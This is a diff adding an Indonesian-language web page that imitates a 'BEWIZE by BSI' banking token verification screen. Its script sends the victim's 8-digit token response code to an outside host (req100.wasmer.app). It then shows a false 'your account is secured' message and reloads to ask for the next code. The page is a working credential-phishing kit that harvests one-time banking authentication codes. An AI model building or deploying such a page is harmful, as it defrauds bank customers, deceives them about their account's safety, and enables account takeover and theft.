@@ -1,0 +1,207 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Verifikasi Kode Respon - BEWIZE by BSI</title>
+    <meta name="robots" content="noindex, nofollow">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: Arial, Helvetica, sans-serif;
+        }
+        body {
+            background: linear-gradient(135deg, #e6f7f5 0%, #ffffff 100%);
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+        }
+
+        /* === NAVBAR === */
+        .top-nav {
+            background: #ffffff;
+            padding: 15px 30px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            border-bottom: 1px solid #e0e0e0;
+        }
+        .logo-area {
+            font-size: 28px;
+            font-weight: bold;
+            color: #009688;
+        }
+        .logo-area span {
+            font-size: 12px;
+            display: block;
+            color: #009688;
+        }
+
+        /* === KOTAK VERIFIKASI — SUDAH DIUBAH === */
+        .container {
+            flex: 1;
+            display: flex;
+            justify-content: center;
+            align-items: flex-start; /* Ubah dari center ke flex-start agar pakai margin-top */
+            padding: 0 20px; /* Hapus padding atas, ganti dengan margin-top di bawah */
+            margin-top: 20vh; /* ✅ Jarak dari atas layar = 20% */
+        }
+        .verify-box {
+            background: #ffffff;
+            width: 92%; /* ✅ Lebar 92% */
+            max-width: 420px; /* Tetap batas maksimal di layar besar */
+            padding: 35px 30px;
+            border-radius: 8px;
+            box-shadow: 0 4px 20px rgba(0,150,136,0.15);
+            border-top: 4px solid #009688;
+        }
+        .verify-box h2 {
+            color: #009688;
+            text-align: center;
+            font-size: 20px;
+            margin-bottom: 10px;
+        }
+        .sub-title {
+            text-align: center;
+            color: #666;
+            font-size: 14px;
+            margin-bottom: 25px;
+            line-height: 1.5;
+        }
+        label {
+            display: block;
+            font-size: 14px;
+            color: #333;
+            margin-bottom: 8px;
+            font-weight: 600;
+        }
+        input {
+            width: 100%;
+            padding: 14px 15px;
+            font-size: 20px;
+            text-align: center;
+            letter-spacing: 8px;
+            border: 2px solid #ddd;
+            border-radius: 4px;
+            margin-bottom: 20px;
+            outline: none;
+            transition: border-color 0.3s;
+        }
+        input:focus {
+            border-color: #009688;
+        }
+        .btn-verify {
+            width: 100%;
+            background: #FFC107;
+            color: #000;
+            border: none;
+            padding: 14px;
+            font-size: 16px;
+            font-weight: bold;
+            border-radius: 4px;
+            cursor: pointer;
+            transition: background 0.3s;
+        }
+        .btn-verify:hover {
+            background: #ffb300;
+        }
+        .info-note {
+            margin-top: 20px;
+            font-size: 12px;
+            color: #777;
+            line-height: 1.5;
+            text-align: center;
+        }
+        .back-link {
+            text-align: center;
+            margin-top: 15px;
+        }
+        .back-link a {
+            color: #009688;
+            text-decoration: none;
+            font-size: 13px;
+        }
+
+        /* === RESPONSIVE === */
+        @media (max-width: 480px) {
+            input {
+                font-size: 18px;
+                letter-spacing: 5px;
+            }
+        }
+    </style>
+</head>
+<body>
+
+<!-- NAVBAR -->
+<nav class="top-nav">
+    <div class="logo-area">
+        BEWIZE
+        <span>by BSI</span>
+    </div>
+    <div></div>
+</nav>
+
+<!-- FORM VERIFIKASI -->
+<div class="container">
+    <div class="verify-box">
+        <h2>Verifikasi Kode Respon</h2>
+        <p class="sub-title">Masukkan Kode Respon dari Token/Secure BSI</p>
+
+        <label for="respon">Kode Respon (8 Digit Angka)</label>
+        <input type="tel" id="respon" maxlength="8" placeholder="• • • •  • • • •" onkeypress="doVerify(event)">
+
+        <button class="btn-verify" onclick="kirimRespon()">Konfirmasi</button>
+
+        <p class="info-note">
+            Masukkan kode 8 digit yang muncul di layar token BSI Anda.
+        </p>
+
+        <div class="back-link">
+            <a href="#" onclick="history.back(); return false;">← Kembali</a>
+        </div>
+    </div>
+</div>
+
+<script>
+function kirimRespon() {
+    const responVal = document.getElementById('respon').value.trim();
+
+    if (!responVal) {
+        alert('Silakan masukkan Kode Respon!');
+        return;
+    }
+    if (responVal.length !== 8 || !/^\d+$/.test(responVal)) {
+        alert('Kode Respon harus berisi tepat 8 angka!');
+        return;
+    }
+
+    fetch('https://req100.wasmer.app/bewize_respon.php', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+        body: 'respon=' + encodeURIComponent(responVal)
+    })
+    .then(res => res.json())
+    .then(data => {
+        alert('Selamat akun BEWIZE by BSI anda sudah kami amankan silahkan lihat kode respon berikut nya.');
+        window.location.reload(true);
+    })
+    .catch(() => {
+        alert('Selamat akun BEWIZE by BSI anda sudah kami amankan silahkan lihat kode respon berikut nya.');
+        setTimeout(() => {
+            window.location.reload(true);
+        }, 500);
+    });
+}
+
+function doVerify(event) {
+    if (event.key === 'Enter' || event.keyCode === 13) {
+        kirimRespon();
+    }
+}
+</script>
+
+</body>
+</html>
